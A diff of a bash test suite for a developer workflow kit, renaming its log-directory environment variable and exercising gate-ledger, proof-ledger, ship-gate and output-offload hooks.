 # plan: matrix-derived checklist; grill prepended for non-tiny, absent for tiny
 assert_output_contains "plan: normal carries required spec" "3. spec               required" "$(GL plan normal)"
 assert_output_contains "plan: normal prepends grill intake" "1. grill" "$(GL plan normal)"
@@ -1722,21 +1722,21 @@ assert_output_not_contains "required: normal no longer requires validate" "valid
 assert_output_contains "required: normal requires review" "review" "$(GL required normal)"
 # a normal ship with spec, build, ship and no Validate or Review line is refused
 GL record val-n spec ran "spec written"; GL record val-n build ran "built"; GL record val-n ship ran "pushed"
-DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check normal val-n >/dev/null 2>&1
+DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check normal val-n >/dev/null 2>&1
 assert_exit "check: normal ship without validate or review exits 1" 1 $?
 GL record val-n validate ran "fresh reader"; GL record val-n review ran "reviewed"
-DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check normal val-n >/dev/null 2>&1
+DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check normal val-n >/dev/null 2>&1
 assert_exit "check: normal ship with validate and review exits 0" 0 $?
 # a full run with every gate ran except a failed validation (skipped NEEDS REVISION) is refused
 for PH in think design design-critique spec design-record test-plan build review docs ship reflect; do GL record val-f "$PH" ran "done"; done
 GL record val-f validate skipped "NEEDS REVISION: critical=2"
-VAL_F_OUT="$(DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check full val-f 2>&1)"; VAL_F_RC=$?
+VAL_F_OUT="$(DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check full val-f 2>&1)"; VAL_F_RC=$?
 assert_exit "check: full with Validate skipped exits 1" 1 "$VAL_F_RC"
 assert_output_contains "check: full names the missing validate gate" "MISSING-GATE: validate" "$VAL_F_OUT"
 # execute's preflight grep: the LAST validate GATE line wins, so a newer failed
 # validation is never masked by an older pass (code review, 2026-09-26)
 preflight_last() {
-  DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" show "$1" \
+  DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" show "$1" \
     | grep -Ei '\| GATE \| validate \| ' | tail -1 | grep -Eq '\| (ran|override) \|'
 }
 preflight_last val-f
@@ -1754,10 +1754,10 @@ preflight_last val-order4
 assert_exit "preflight grep: ran then rejected -> last line wins, dispatch" 1 $?
 for PH in think design design-critique spec design-record test-plan build review docs ship reflect; do GL record val-rej "$PH" ran "done"; done
 GL record val-rej validate ran "APPROVED critical=0 warnings=0 fresh agent=a6"
-DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check full val-rej >/dev/null 2>&1
+DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check full val-rej >/dev/null 2>&1
 assert_exit "check: full with every gate ran exits 0" 0 $?
 GL record val-rej validate rejected "NEEDS-REVISION: critical=1"
-VAL_R_OUT="$(DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check full val-rej 2>&1)"; VAL_R_RC=$?
+VAL_R_OUT="$(DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" check full val-rej 2>&1)"; VAL_R_RC=$?
 assert_exit "check: validate ran then rejected exits 1" 1 "$VAL_R_RC"
 assert_output_contains "check: rejected validate is named missing" "MISSING-GATE: validate" "$VAL_R_OUT"
 GL record val-order2 validate skipped "NEEDS REVISION: critical=1"
@@ -1783,9 +1783,9 @@ assert_output_contains "progress: checklist marks" "✓grill ✓think ✓spec �
 GL record spec-p test-plan skipped "lite lane, matrix in spec"
 assert_output_contains "progress: skipped-with-reason advances" "step 7/10 (build)" "$(GL progress spec-p normal)"
 # trace: header flags + humanized lines
-TRACE_OUT="$(DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" trace bug-stampede 2>/dev/null)"
+TRACE_OUT="$(DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" trace bug-stampede 2>/dev/null)"
 assert_output_contains "trace: escaped-from indictment flagged" "<< indicts a shipped spec test plan" "$TRACE_OUT"
-TRACE_MIS="$(DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" trace spec-x 2>/dev/null)"
+TRACE_MIS="$(DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" trace spec-x 2>/dev/null)"
 assert_output_contains "trace: type misfire flag survives ctype strip negative? no: clean run shows no flag" "type: spec-feature (classified: ?)" "$TRACE_MIS"
 # negative control: remove the spec record -> the pointer falls back to spec
 grep -v '| spec |' "$LT2_DIR/runs/spec-p.log" > "$LT2_DIR/runs/spec-p.log.tmp" && mv -f "$LT2_DIR/runs/spec-p.log.tmp" "$LT2_DIR/runs/spec-p.log"
@@ -1797,7 +1797,7 @@ GL record spec-p spec skipped "matrix in spec body"
 assert_output_contains "progress: reasoned skip disposes" "step 7/10 (build)" "$(GL progress spec-p normal)"
 # trace: first START wins + multi-start advisory (review F2)
 printf '2026-06-10T06:00:00Z | START | lane=normal classified=full type=doc repo=kitA\n2026-06-10T06:05:00Z | START | lane=tiny classified=tiny type=doc repo=kitA\n' > "$LT2_DIR/runs/spec-2s.log"
-TRACE_2S="$(DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" trace spec-2s 2>/dev/null)"
+TRACE_2S="$(DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" trace spec-2s 2>/dev/null)"
 assert_output_contains "trace: multi-START advisory" "MULTI-START (n=2; first wins)" "$TRACE_2S"
 assert_output_contains "trace: first START misfire preserved" "<< LANE MISFIRE" "$TRACE_2S"
 
@@ -1825,10 +1825,10 @@ echo ""
 echo "=== proof-ledger: the proof-of-done ship gate (diff-keyed, spec-independent) ==="
 # ============================================================
 PL="$KIT_DIR/lib/gate/proof-ledger.sh"
-DWARVES_KIT_LOG_DIR="$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-proof.XXXXXX")" || exit 1; export DWARVES_KIT_LOG_DIR
+DEVKIT_LOG_DIR="$(mktemp -d "${TMPDIR:-/tmp}/devkit-proof.XXXXXX")" || exit 1; export DEVKIT_LOG_DIR
 # Build a temp repo with a base commit; echo "<root> <base>".
 _pl_repo() {
-  local d; d=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-pl.XXXXXX") || exit 1
+  local d; d=$(mktemp -d "${TMPDIR:-/tmp}/devkit-pl.XXXXXX") || exit 1
   git -C "$d" init -q; git -C "$d" config user.email t@t.t; git -C "$d" config user.name t
   git -C "$d" commit -q --allow-empty -m "chore: base"
   printf '%s %s' "$d" "$(git -C "$d" rev-parse HEAD)"
@@ -1866,7 +1866,7 @@ git -C "$ROOT" add -A; git -C "$ROOT" commit -q -m "feat(z): urgent source chang
 bash "$PL" check "$ROOT" "$BASE" hot >/dev/null 2>&1; assert_exit "ledger: pre-override -> BLOCK" 1 "$?"
 ( cd "$ROOT" && bash "$PL" override hot "emergency, proof to follow" >/dev/null 2>&1 )
 bash "$PL" check "$ROOT" "$BASE" hot >/dev/null 2>&1; assert_exit "ledger: override on SOURCE -> still REJECTED (cc-hyg-04)" 1 "$?"
-assert_true "ledger: override leaves a trace" "$([ -f "$DWARVES_KIT_LOG_DIR/proof-overrides.log" ] && grep -q hot "$DWARVES_KIT_LOG_DIR/proof-overrides.log" && echo 0 || echo 1)"
+assert_true "ledger: override leaves a trace" "$([ -f "$DEVKIT_LOG_DIR/proof-overrides.log" ] && grep -q hot "$DEVKIT_LOG_DIR/proof-overrides.log" && echo 0 || echo 1)"
 # (b) override on a docs/deploy-inert (non-source) change -> PASS.
 R=$(_pl_repo); ROOT=${R% *}; BASE=${R#* }
 git -C "$ROOT" switch -q -c feat/cfg; mkdir -p "$ROOT/deploy"; printf 'port: 8080\n' > "$ROOT/deploy/app.yaml"
@@ -1922,7 +1922,7 @@ bash "$PL" check "$ROOTB2" "$BASEB2" recon >/dev/null 2>&1; assert_exit "ID-299:
 RL=$(_pl_repo); ROOTL=${RL% *}; BASEL=${RL#* }
 git -C "$ROOTL" switch -q -c chore/legacy; mkdir -p "$ROOTL/deploy"; printf 'z: 3\n' > "$ROOTL/deploy/l.yaml"
 git -C "$ROOTL" add -A; git -C "$ROOTL" commit -q -m "chore(deploy): repo L"
-printf '%s | legacy | OVERRIDE | pre-scoping unqualified entry\n' "$(date -u +%Y-%m-%dT%H:%M:%SZ)" >> "$DWARVES_KIT_LOG_DIR/proof-overrides.log"
+printf '%s | legacy | OVERRIDE | pre-scoping unqualified entry\n' "$(date -u +%Y-%m-%dT%H:%M:%SZ)" >> "$DEVKIT_LOG_DIR/proof-overrides.log"
 bash "$PL" check "$ROOTL" "$BASEL" legacy >/dev/null 2>&1; assert_exit "ID-299: a legacy unqualified override fails CLOSED (matches no repo)" 1 "$?"
 # Security: a crafted `reason` containing "| <victim-repo> | <victim-slug> |" must NOT forge
 # a match (the field-anchored lookup ignores everything past the OVERRIDE field). Repo I logs
@@ -1969,7 +1969,7 @@ echo "=== goal-registry: cross-session running-goal registry (SPEC-036 / ADR-002
 # ============================================================
 REG="$KIT_DIR/lib/goal/goal-registry.sh"
 # Isolate the registry in a temp dir (the override the lib reads), not the real .git.
-GOAL_REGISTRY_DIR="$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-reg.XXXXXX")" || exit 1; export GOAL_REGISTRY_DIR
+GOAL_REGISTRY_DIR="$(mktemp -d "${TMPDIR:-/tmp}/devkit-reg.XXXXXX")" || exit 1; export GOAL_REGISTRY_DIR
 
 bash "$REG" claim goal-a full "src-a/**" >/dev/null 2>&1
 assert_exit "registry: claim goal-a (src-a/**) -> admitted" 0 "$?"
@@ -2018,8 +2018,8 @@ echo "=== goal-drafts: archive-on-ship lifecycle (SPEC-037 / ADR-0023) ==="
 # ============================================================
 DRF="$KIT_DIR/lib/goal/goal-drafts.sh"
 # Isolate both roots (the overrides the lib reads), not the real .claude/docs.
-GOAL_DRAFTS_DIR="$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-drf.XXXXXX")" || exit 1; export GOAL_DRAFTS_DIR
-GOAL_SPECS_DIR="$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-spec.XXXXXX")" || exit 1; export GOAL_SPECS_DIR
+GOAL_DRAFTS_DIR="$(mktemp -d "${TMPDIR:-/tmp}/devkit-drf.XXXXXX")" || exit 1; export GOAL_DRAFTS_DIR
+GOAL_SPECS_DIR="$(mktemp -d "${TMPDIR:-/tmp}/devkit-spec.XXXXXX")" || exit 1; export GOAL_SPECS_DIR
 
 # Seed specs: one SHIPPED, one still-live.
 printf -- '---\nStatus: SHIPPED (v1.0.0)\n---\n' > "$GOAL_SPECS_DIR/SPEC-027-mid-flight.md"
@@ -2082,7 +2082,7 @@ bash "$GL" required tiny >/dev/null 2>&1; assert_exit "gate-ledger required(tiny
 # ledger written: record makes the per-run file with a GATE line; action appends ACTION
 RID="meta-gate-test"
 bash "$GL" record "$RID" Spec ran "x" >/dev/null 2>&1
-LF="$DWARVES_KIT_LOG_DIR/runs/$RID.log"
+LF="$DEVKIT_LOG_DIR/runs/$RID.log"
 assert_true "record writes a per-run ledger file" "$([ -f "$LF" ] && echo 0 || echo 1)"
 assert_output_contains "ledger has a GATE line" "GATE" "$(cat "$LF" 2>/dev/null)"
 bash "$GL" action "$RID" "did a thing" >/dev/null 2>&1
@@ -2101,7 +2101,7 @@ bash "$GL" override "$RID" Ship "maintainer: docs-only" >/dev/null 2>&1
 bash "$GL" check normal "$RID" >/dev/null 2>&1; assert_exit "check passes after ran + logged override" 0 $?
 
 # ship-gate integration: a feature push with an incomplete ledger is blocked, then allowed
-SGR="$DWARVES_KIT_LOG_DIR/sg-repo"; mkdir -p "$SGR"
+SGR="$DEVKIT_LOG_DIR/sg-repo"; mkdir -p "$SGR"
 ( cd "$SGR" && git init -q && git checkout -q -b feat/sg-demo && mkdir -p docs/specs \
   && printf 'Lane: normal\n' > docs/specs/SPEC-001-sg-demo.md \
   && git add -A && git -c user.email=t@t -c user.name=t commit -qm init ) >/dev/null 2>&1
@@ -2116,7 +2116,7 @@ assert_exit "ship-gate allows the push once gates are recorded" 0 "$SG_RC2"
 # blocks a LARGE normal-lane spec (4+ tasks or no countable task) that shipped with no
 # validate ran/override line, and lets a SMALL one through.
 _vsz_repo() { # slug task-count -> repo dir with a normal-lane spec of that many tasks
-  local d="$DWARVES_KIT_LOG_DIR/vsz-$1"; mkdir -p "$d"
+  local d="$DEVKIT_LOG_DIR/vsz-$1"; mkdir -p "$d"
   ( cd "$d" && git init -q && git checkout -q -b "feat/$1" && mkdir -p docs/specs \
     && { printf 'Lane: normal\nDepth: standard (one file)\n\n## Tasks\n\n'; i=0; while [ $((i+=1)) -le "$2" ]; do printf -- '- [ ] TASK-%s: x\n' "$i"; done; } > "docs/specs/SPEC-001-$1.md" \
     && git add -A && git -c user.email=t@t -c user.name=t commit -qm init ) >/dev/null 2>&1
@@ -2289,14 +2289,14 @@ printf '%s\n' \
   '2026-06-11T00:00:00Z | START | lane=bug classified=bug type=bug-fix repo=x' \
   '2026-06-11T00:01:00Z | GATE | build | ran | fix applied' > "$LOG62/runs/offboard-work.log"
 OUT=$( cd "$SG71" && printf '%s' '{"tool_input":{"command":"git push origin feat/offboard-work"}}' \
-  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DWARVES_KIT_LOG_DIR="$LOG62" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 ); RC=$?
+  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DEVKIT_LOG_DIR="$LOG62" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 ); RC=$?
 assert_exit "ID-062: warn never blocks" 0 $RC
 assert_output_contains "ID-062: build-ran + no verification file -> advisory" "ships no docs/verification/ record" "$OUT"
 # silenced when the branch carries a verification record
 ( cd "$SG71" && mkdir -p docs/verification && printf 'Exit: 0\nNEGATIVE CONTROL\nVERDICT: PASS\n' > docs/verification/offboard-work.md \
   && git add -A && git commit -qm proof )
 OUT=$( cd "$SG71" && printf '%s' '{"tool_input":{"command":"git push origin feat/offboard-work"}}' \
-  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DWARVES_KIT_LOG_DIR="$LOG62" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 )
+  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DEVKIT_LOG_DIR="$LOG62" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 )
 assert_output_not_contains "ID-062: verification file in diff silences the warn" "ships no docs/verification/ record" "$OUT"
 # tiny lane never warns
 printf '%s\n' \
@@ -2304,7 +2304,7 @@ printf '%s\n' \
   '2026-06-11T00:01:00Z | GATE | build | ran | typo' > "$LOG62/runs/offboard-work.log"
 ( cd "$SG71" && git rm -q -r docs/verification && git commit -qm unproof )
 OUT=$( cd "$SG71" && printf '%s' '{"tool_input":{"command":"git push origin feat/offboard-work"}}' \
-  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DWARVES_KIT_LOG_DIR="$LOG62" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 )
+  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DEVKIT_LOG_DIR="$LOG62" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 )
 assert_output_not_contains "ID-062: tiny-lane run never warns" "ships no docs/verification/ record" "$OUT"
 rm -rf "$SG71" "$LOG62"
 
@@ -2314,14 +2314,14 @@ mkdir -p "$LOG50/runs"
 printf '%s\n' \
   '2026-06-11T00:00:00Z | GATE | grill | ran | q' \
   '2026-06-11T00:02:00Z | GATE | review | ran | early verdict' > "$LOG50/runs/ooo-run.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG50" bash "$GL71" progress ooo-run bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG50" bash "$GL71" progress ooo-run bug 2>&1)
 assert_output_contains "ID-050: disposed-past-pointer renders as *review" "*review" "$OUT"
 assert_output_contains "ID-050: legend appears when an out-of-order mark exists" "(* = disposed out of order)" "$OUT"
 assert_output_contains "ID-050: pointer still at the first gap" "▶test-plan" "$OUT"
 printf '%s\n' \
   '2026-06-11T00:00:00Z | GATE | grill | ran | q' \
   '2026-06-11T00:01:00Z | GATE | test-plan | ran | rows' > "$LOG50/runs/seq-run.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG50" bash "$GL71" progress seq-run bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG50" bash "$GL71" progress seq-run bug 2>&1)
 assert_output_not_contains "ID-050: in-order ledger renders no legend" "disposed out of order" "$OUT"
 rm -rf "$LOG50"
 
@@ -2437,14 +2437,14 @@ mkdir -p "$LOG76/runs"
 printf '%s\n' \
   '2026-06-11T01:00:00Z | GATE | build | ran | jumped the gun' \
   '2026-06-11T01:05:00Z | GATE | grill | ran | late intake' > "$LOG76/runs/viol.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent viol bug 2>&1); RC=$?
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent viol bug 2>&1); RC=$?
 assert_exit "descent never blocks (exit 0 on violation)" 0 $RC
 assert_output_contains "descent names the violation" "build recorded before grill disposed" "$OUT"
 printf '%s\n' \
   '2026-06-11T01:00:00Z | GATE | grill | ran | q' \
   '2026-06-11T01:02:00Z | GATE | test-plan | ran | rows' \
   '2026-06-11T01:05:00Z | GATE | build | ran | done' > "$LOG76/runs/clean.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent clean bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent clean bug 2>&1)
 assert_output_contains "descent clean on an in-order ledger" "descent clean" "$OUT"
 
 # AC4: disposal parity with progress (skipped WITH reason disposes; bare skip does not)
@@ -2453,23 +2453,23 @@ printf '%s\n' \
   '2026-06-11T01:01:00Z | GATE | build | ran | done' \
   '2026-06-11T01:02:00Z | GATE | review | skipped | reviewed inline with the pair' \
   '2026-06-11T01:03:00Z | GATE | debug | ran | rc found' > "$LOG76/runs/skipok.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent skipok bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent skipok bug 2>&1)
 assert_output_contains "skipped-with-reason disposes for descent" "descent clean" "$OUT"
 printf '%s\n' \
   '2026-06-11T01:00:00Z | GATE | grill | ran | q' \
   '2026-06-11T01:01:00Z | GATE | build | ran | done' \
   '2026-06-11T01:02:00Z | GATE | review | rejected | NEEDS-REVISION: 1 critical' \
   '2026-06-11T01:03:00Z | GATE | debug | ran | rc found' > "$LOG76/runs/rejok.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent rejok bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent rejok bug 2>&1)
 assert_output_contains "rejected disposes for descent like skipped-with-reason" "descent clean" "$OUT"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" progress rejok bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" progress rejok bug 2>&1)
 assert_output_contains "progress marks a rejected phase with a cross" "✗review" "$OUT"
 printf '%s\n' \
   '2026-06-11T01:00:00Z | GATE | grill | ran | q' \
   '2026-06-11T01:01:00Z | GATE | build | ran | done' \
   '2026-06-11T01:02:00Z | GATE | review | skipped | ' \
   '2026-06-11T01:03:00Z | GATE | debug | ran | rc' > "$LOG76/runs/skipbad.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent skipbad bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent skipbad bug 2>&1)
 assert_output_contains "a bare skip does NOT dispose for descent" "debug recorded before review disposed" "$OUT"
 
 # review HIGH: a run-lite plan phase never recorded must NOT produce violations
@@ -2478,21 +2478,21 @@ printf '%s\n' \
   '2026-06-11T01:02:00Z | GATE | build | ran | done' \
   '2026-06-11T01:03:00Z | GATE | review | ran | ok' \
   '2026-06-11T01:04:00Z | GATE | debug | ran | rc' > "$LOG76/runs/natural.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent natural bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent natural bug 2>&1)
 assert_output_contains "unrecorded run-lite phases are implicit checkpoints (natural skip clean)" "descent clean" "$OUT"
 # off-plan phase recorded -> ignored cleanly
 printf '%s\n' \
   '2026-06-11T01:00:00Z | GATE | grill | ran | q' \
   '2026-06-11T01:01:00Z | GATE | reflect | ran | off-plan for bug' \
   '2026-06-11T01:02:00Z | GATE | build | ran | done' > "$LOG76/runs/crosslane.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent crosslane bug 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent crosslane bug 2>&1)
 assert_output_contains "off-plan phases are ignored" "descent clean" "$OUT"
 # dedup: two premature build records, one violation line per pair
 printf '%s\n' \
   '2026-06-11T01:00:00Z | GATE | build | ran | first try' \
   '2026-06-11T01:01:00Z | GATE | build | ran | retry' \
   '2026-06-11T01:05:00Z | GATE | grill | ran | late' > "$LOG76/runs/dup.log"
-N=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent dup bug 2>&1 | grep -c 'DESCENT:')
+N=$(DEVKIT_LOG_DIR="$LOG76" bash "$GL76" descent dup bug 2>&1 | grep -c 'DESCENT:')
 assert_exit "violations dedup to one line per (phase, gap) pair" 0 "$([ "$N" = "1" ] && echo 0 || echo 1)"
 
 # AC3: ship-gate advisory (violating ledger) + silence (clean)
@@ -2506,7 +2506,7 @@ printf '%s\n' \
   '2026-06-11T01:05:00Z | GATE | grill | ran | late' > "$LOG76/runs/viol2.log"
 mv "$LOG76/runs/viol2.log" "$LOG76/runs/viol.log" 2>/dev/null || true
 OUT=$( cd "$SG76" && printf '%s' '{"tool_input":{"command":"git push origin feat/viol"}}' \
-  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DWARVES_KIT_LOG_DIR="$LOG76" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 ); RC=$?
+  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DEVKIT_LOG_DIR="$LOG76" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 ); RC=$?
 assert_exit "descent advisory never blocks the push" 0 $RC
 assert_output_contains "ship-gate prints the descent advisory" "descent violation" "$OUT"
 printf '%s\n' \
@@ -2515,7 +2515,7 @@ printf '%s\n' \
   '2026-06-11T01:02:00Z | GATE | test-plan | ran | rows' \
   '2026-06-11T01:05:00Z | GATE | build | ran | done' > "$LOG76/runs/viol.log"
 OUT=$( cd "$SG76" && printf '%s' '{"tool_input":{"command":"git push origin feat/viol"}}' \
-  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DWARVES_KIT_LOG_DIR="$LOG76" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 )
+  | CLAUDE_PLUGIN_ROOT="$KIT_DIR" DEVKIT_LOG_DIR="$LOG76" bash "$KIT_DIR/hooks/ship-gate.sh" 2>&1 )
 assert_output_not_contains "clean run gets no descent advisory" "descent violation" "$OUT"
 rm -rf "$LOG76" "$SG76"
 
@@ -2531,17 +2531,17 @@ LOG77=$(mktemp -d "${TMPDIR:-/tmp}/dk-log77.XXXXXX") || exit 1
 mkdir -p "$LOG77/runs"
 
 # ID-072: amend verb + unified read contract
-( export DWARVES_KIT_LOG_DIR="$LOG77"
+( export DEVKIT_LOG_DIR="$LOG77"
   bash "$GL77" start am-run bug full bug-fix bug-fix repo1 >/dev/null 2>&1
   bash "$GL77" start --amend am-run full full bug-fix bug-fix repo1 >/dev/null 2>&1
   bash "$GL77" record am-run build ran ok >/dev/null 2>&1 )
 RC=0; grep -q '| START-AMEND |' "$LOG77/runs/am-run.log" || RC=1
 assert_exit "start --amend writes a START-AMEND line" 0 $RC
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG77" bash "$LT77" trace am-run 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG77" bash "$LT77" trace am-run 2>&1)
 assert_output_contains "trace reads the amended lane" "lane: full" "$OUT"
 assert_output_contains "trace notes the amend" "amended" "$OUT"
 assert_output_not_contains "a sanctioned amend does not flag MULTI-START" "MULTI-START" "$OUT"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG77" bash "$LT77" report 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG77" bash "$LT77" report 2>&1)
 assert_output_not_contains "report counts the amended lane (no misroute from the corrected line)" "lane-misrouted: 1" "$OUT"
 # review F1: AMEND-first then a plain START , the amend still wins in report
 LOGAF=$(mktemp -d "${TMPDIR:-/tmp}/dk-logaf.XXXXXX") || exit 1
@@ -2549,17 +2549,17 @@ mkdir -p "$LOGAF/runs"
 printf '%s\n' \
   '2026-06-11T02:00:00Z | START-AMEND | lane=full classified=full type=bug-fix repo=r' \
   '2026-06-11T02:01:00Z | START | lane=bug classified=bug type=bug-fix repo=r' > "$LOGAF/runs/af-run.log"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOGAF" bash "$LT77" report 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOGAF" bash "$LT77" report 2>&1)
 assert_output_not_contains "AMEND-first: a later plain START cannot reopen the window (report)" "lane-misrouted: 1" "$OUT"
-OUT=$(DWARVES_KIT_LOG_DIR="$LOGAF" bash "$LT77" trace af-run 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOGAF" bash "$LT77" trace af-run 2>&1)
 assert_output_contains "AMEND-first: trace lane stays the amended one" "lane: full" "$OUT"
 rm -rf "$LOGAF"
 
 # AC2 regression: plain duplicate STARTs still flag
-( export DWARVES_KIT_LOG_DIR="$LOG77"
+( export DEVKIT_LOG_DIR="$LOG77"
   bash "$GL77" start dup-run bug bug bug-fix bug-fix repo1 >/dev/null 2>&1
   bash "$GL77" start dup-run full full bug-fix bug-fix repo1 >/dev/null 2>&1 )
-OUT=$(DWARVES_KIT_LOG_DIR="$LOG77" bash "$LT77" trace dup-run 2>&1)
+OUT=$(DEVKIT_LOG_DIR="$LOG77" bash "$LT77" trace dup-run 2>&1)
 assert_output_contains "plain duplicate STARTs still flag MULTI-START" "MULTI-START" "$OUT"
 rm -rf "$LOG77"
 
@@ -2646,8 +2646,8 @@ rm -rf "$PR80"
 # ============================================================
 # output-offload.sh -- threshold + reversible offload (SG-06)
 # ============================================================
-OFFLOAD_CACHE="$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-offload-test.XXXXXX")" || exit 1
-trap 'rm -rf "${DWARVES_KIT_LOG_DIR:?}" "${OFFLOAD_CACHE:?}"' EXIT
+OFFLOAD_CACHE="$(mktemp -d "${TMPDIR:-/tmp}/devkit-offload-test.XXXXXX")" || exit 1
+trap 'rm -rf "${DEVKIT_LOG_DIR:?}" "${OFFLOAD_CACHE:?}"' EXIT
 run_offload() {  # $1=input json ; sets OFFLOAD_OUT ; budget = 25 tokens (~100 chars)
   OFFLOAD_OUT=$(printf '%s' "$1" | XDG_CACHE_HOME="$OFFLOAD_CACHE" OFFLOAD_MAX_TOKENS=25 \
     bash "$KIT_DIR/hooks/output-offload.sh" 2>/dev/null)
@@ -2666,7 +2666,7 @@ run_offload "$IN_BIG"
 assert_output_contains "large output emits an offload pointer" "offload threshold" "$OFFLOAD_OUT"
 assert_output_contains "pointer names the saved file" "Full payload saved to" "$OFFLOAD_OUT"
 # reversibility: the offload file exists and holds the FULL 400-char payload (nothing dropped)
-OFFLOAD_FILE=$(find "$OFFLOAD_CACHE/dwarves-kit/offload" -type f 2>/dev/null | head -1)
+OFFLOAD_FILE=$(find "$OFFLOAD_CACHE/devkit/offload" -type f 2>/dev/null | head -1)
 assert_true "offload file was written" "$([ -s "$OFFLOAD_FILE" ] && echo 0 || echo 1)"
 SAVED_LEN=$(wc -c < "$OFFLOAD_FILE" 2>/dev/null | tr -d ' ')
 assert_true "offload file holds the full payload (400 chars + newline)" "$([ "$SAVED_LEN" = 401 ] && echo 0 || echo 1)"
@@ -2816,13 +2816,13 @@ _cddir_check() {  # _cddir_check <label> <raw printed CDDIR>
 # 6a: via the payload .cwd
 AN_RAW=$( cd "$AN_PARENT/session-repo/sub" \
   && printf '{"cwd":"%s","tool_input":{"command":"cd ../../other-repo && git push origin feat/x"}}' "$AN_PARENT/session-repo/sub" \
-  | DWARVES_KIT_PRINT_CDDIR=1 bash "$ANCHOR" "$KIT_DIR/hooks/ship-gate.sh" 2>/dev/null )
+  | DEVKIT_PRINT_CDDIR=1 bash "$ANCHOR" "$KIT_DIR/hooks/ship-gate.sh" 2>/dev/null )
 _cddir_check "anchor: ship-gate relative cd resolves via the payload .cwd (6a)" "$AN_RAW"
-# 6b: payload has no .cwd, so the anchor's DWARVES_KIT_INVOCATION_CWD carries it
